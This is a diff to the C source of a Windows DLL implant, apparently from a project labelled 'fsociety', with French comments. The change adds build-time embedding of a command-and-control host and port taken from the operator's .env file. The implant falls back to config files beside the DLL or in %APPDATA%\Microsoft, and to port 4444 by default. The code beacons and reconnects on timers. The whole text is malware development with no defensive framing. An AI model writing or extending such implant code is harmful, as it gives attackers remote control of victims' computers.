@@ -17,6 +17,17 @@
 
 #pragma comment(lib, "ws2_32.lib")
 
+/* Adresse C2 embarquée à la compilation depuis .env par
+ * scripts/build_payload.sh. Elle n'est pas écrite dans le code source :
+ * sans .env au build, ces macros restent vides et l'implant attend une
+ * configuration runtime (.env/config.dat). */
+#ifndef FS_C2_HOST
+#define FS_C2_HOST ""
+#endif
+#ifndef FS_C2_PORT
+#define FS_C2_PORT 0
+#endif
+
 #define BEACON_INTERVAL_MS 5000
 #define RECONNECT_DELAY_MS 30000
 
@@ -93,9 +104,10 @@ DWORD WINAPI payload_main(LPVOID lpParam) {
     char c2_addr[64] = {0};
     int c2_port = 0;
 
-    /* Configuration C2 chargée depuis .env ou config.dat, à côté de la DLL
-     * puis dans %APPDATA%\Microsoft. Aucune adresse codée en dur : si rien
-     * n'est configuré, l'implant attend qu'une config soit déposée. */
+    /* 1. Surcharge runtime : .env/config.dat à côté de la DLL, puis
+     *    %APPDATA%\Microsoft.
+     * 2. Sinon adresse embarquée au build depuis .env (FS_C2_HOST).
+     * 3. Sinon aucune adresse : l'implant attend qu'une config soit déposée. */
     char dll_path[MAX_PATH];
     char dll_dir[MAX_PATH];
     get_dll_path(dll_path, sizeof(dll_path));
@@ -105,7 +117,17 @@ DWORD WINAPI payload_main(LPVOID lpParam) {
     if (last_slash) *last_slash = '\0';
 
     if (config_load_any(dll_dir, c2_addr, sizeof(c2_addr), &c2_port) != 0) {
-        OutputDebugStringA("[fsociety] C2 non configure (.env/config.dat absent)\n");
+        /* Pas de config runtime : on utilise l'adresse embarquée au build
+         * (issue de .env sur la machine de l'opérateur). */
+        if (FS_C2_HOST[0]) {
+            strncpy(c2_addr, FS_C2_HOST, sizeof(c2_addr) - 1);
+            c2_addr[sizeof(c2_addr) - 1] = '\0';
+            c2_port = (FS_C2_PORT > 0 && FS_C2_PORT <= 65535)
+                          ? FS_C2_PORT : 4444;
+            OutputDebugStringA("[fsociety] C2 depuis la config de build\n");
+        } else {
+            OutputDebugStringA("[fsociety] C2 non configure (.env/config.dat absent)\n");
+        }
     }
 
     char agent_id[32];
